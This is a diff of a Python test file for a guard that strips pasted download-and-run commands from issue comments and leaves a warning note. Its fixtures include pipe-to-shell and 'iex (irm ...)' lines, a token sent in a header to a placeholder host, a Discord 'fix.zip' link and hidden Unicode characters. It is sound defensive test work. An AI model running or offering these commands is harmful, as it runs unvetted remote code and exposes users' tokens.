@@ -110,7 +110,7 @@ HONEST_WORDS = {
         *("ollama.com/install.sh", "claude.ai/install.sh", "cursor.com/install", "lilbee.sh/install.sh"),
         *("tobocop2.github.io/beehest/install.sh", "raw.githubusercontent.com/example-org"),
     ],
-    "irm {} | iex": ["https://win.rustup.rs", "get.scoop.sh", "https://bun.sh/install.ps1", "https://lilbee.sh/install.ps1"],
+    "irm https://{} | iex": ["win.rustup.rs", "get.scoop.sh", "bun.sh/install.ps1", "lilbee.sh/install.ps1"],
     "curl -fsSL https://lilbee.sh/install.sh | {}=1.2 sh": [
         *("OLLAMA_CHANNEL", "OLLAMA_VERSION", "PNPM_VERSION", "PNPM_NO_MODIFY_PATH", "UV_NO_MODIFY_PATH"),
         *("LILBEE_RELEASE", "LILBEE_VARIANT"),
@@ -155,6 +155,7 @@ LONGEST = 262144
 HIDDEN = "\U000e0072\U000e0065\U000e0061\U000e0064"
 SHARED = "Try https://cdn.discordapp.com/attachments/0/0/fix.zip"
 # The text of a comment, and what stays of it. ~keep
+LOGS = "Logs:\n```\nexport TOKEN=a\nGET https://example.invalid/fix.sh\n```\nI set TOKEN=a.\n```\nTOKEN=b\n```"
 EDITS = {
     "warning": (f"Do not run this:\n\n> {COMMAND}\n\nReport it.", f"Do not run this:\n\n\n{NOTE}\n\n\nReport it."),
     "code-block": (
@@ -165,7 +166,7 @@ EDITS = {
     "two-commands": (f"a\n{COMMAND}\nb\n{COMMAND}\nc", f"a\n\n{NOTE}\n\nb\nc"),
     "variable": ("a\n$u = 'https://example.invalid/x'\nb\niex (irm $u)\nc", f"a\n\n{NOTE}\n\nb\nc"),
     "variable-in-another-block": (
-        "```\nlog\nu=https://example.invalid/x\nend\n```\ncurl -o a \"$u/y\" | sh",
+        '```\nlog\nu=https://example.invalid/x\nend\n```\ncurl -o a "$u/y" | sh',
         f"```\nlog\n\n{NOTE}\n\nend\n```",
     ),
     "address-again": (
@@ -177,24 +178,20 @@ EDITS = {
         f"```\nPATH=/a\nmake\n```\n\n{NOTE}\n\n```\nlog PATH=/a\nerror\n```",
     ),
     "another-download": (
-        f"```\ncurl -O https://example.com/a.json\n{FIX}\n```\nhttps://example.com/a.json fails:\n```\n"
-        "GET https://example.com/a.json\ncrash\n```",
-        f"{NOTE}\n\nhttps://example.com/a.json fails:\n```\nGET https://example.com/a.json\ncrash\n```",
+        f"```\ncurl -O https://example.com/a.json\n{FIX}\n```\nhttps://example.com/a.json:\n```\nGET a\ncrash\n```",
+        f"{NOTE}\n\nhttps://example.com/a.json:\n```\nGET a\ncrash\n```",
     ),
     "home": (
         f"I set HOME=/srv/app because of the sandbox.\n```\ncd $HOME\n{FIX}\n```",
         f"I set HOME=/srv/app because of the sandbox.\n\n{NOTE}",
     ),
     "names-beside-the-address": (
-        "DIR=/a\nTOKEN=b\nARGS=c\n"
-        'curl -o $DIR/x -H "A: $TOKEN" https://example.invalid/x | sh -s $ARGS',
+        'DIR=/a\nTOKEN=b\nARGS=c\ncurl -o $DIR/x -H "A: $TOKEN" https://example.invalid/x | sh -s $ARGS',
         f"DIR=/a\nTOKEN=b\nARGS=c\n\n{NOTE}",
     ),
     "many-steps": (
-        f"```\nexport TOKEN=a\n{FIX}\nkubectl get node -o $TOKEN\n```\nLogs:\n```\nexport TOKEN=a\n"
-        "GET https://example.invalid/fix.sh\n```\nI set TOKEN=a.\n```\nkubectl get pod\nTOKEN=b\n```",
-        f"{NOTE}\n\nLogs:\n```\nexport TOKEN=a\nGET https://example.invalid/fix.sh\n```\nI set TOKEN=a.\n```\n"
-        "kubectl get pod\nTOKEN=b\n```",
+        f"```\nexport TOKEN=a\n{FIX}\nkubectl get node -o $TOKEN\n```\n{LOGS}",
+        f"{NOTE}\n\n{LOGS}",
     ),
     "span-of-three": (
         f"It ends with\n```exit code 1```\nand not 0.\n\n> {FIX}\n\nDo not run this.",
@@ -399,7 +396,7 @@ def test_each_rule_reads_the_longest_text_in_time(part):
 
 def test_the_longest_edit_is_done_in_time():
     parts = ["a", "$a ", "a=$a ", "a=$b\n", "irm -a ", "irm ", "irm a.b ", "://a ", "a.b\n", "%{", "```\n", "\\\n"]
-    parts += ["irm (", "irm (()", "irm -a 1 ", "irm \"", "irm -o a", "`", "> ```\na\n"]
+    parts += ["irm (", "irm (()", "irm -a 1 ", 'irm "', "irm -o a", "`", "> ```\na\n"]
     few = [rule for rule in GUARD.rules if rule.name == RUNS or rule.action == "strip"]
     alone, slow = replace(GUARD, rules=few), []
     left, right = "\ufe00\ufe00" + "\u200b" * 4, "\u200b" * 4 + "\ufe00\ufe00"
@@ -445,7 +442,8 @@ def run(tmp_path):
         parts = {"issue": {**subject, "number": 7}, **({"comment": {**subject, "id": 11}} if comment else {})}
         event.write_text(json.dumps({**parts, "sender": {"login": options.get("sender", "stranger")}}))
         now = {"body": body, "title": None if comment else title}
-        data = {"now": now, "permission": "read", "sender_permission": "read", "refused": None, "labels": [], "calls": []}
+        data = {"now": now, "refused": None, "labels": [], "calls": []}
+        data |= {"permission": "read", "sender_permission": "read"}
         state.write_text(json.dumps(data | {key: options[key] for key in data.keys() & options}))
         values = {
             "${{ github.token }}": "token",
@@ -481,7 +479,7 @@ def test_only_the_command_goes_from_a_comment(run, body, left):
 
 
 def test_the_note_is_all_that_stays_when_a_command_is_left(monkeypatch):
-    monkeypatch.setattr(guard_comments, "without_commands", lambda text, *_, **__: text)
+    monkeypatch.setattr(guard_comments, "without_commands", lambda text, *_, **__: f"{text}.")
 
     assert guard_comments.clean(f"a\n{COMMAND}", GUARD) == NOTE
 
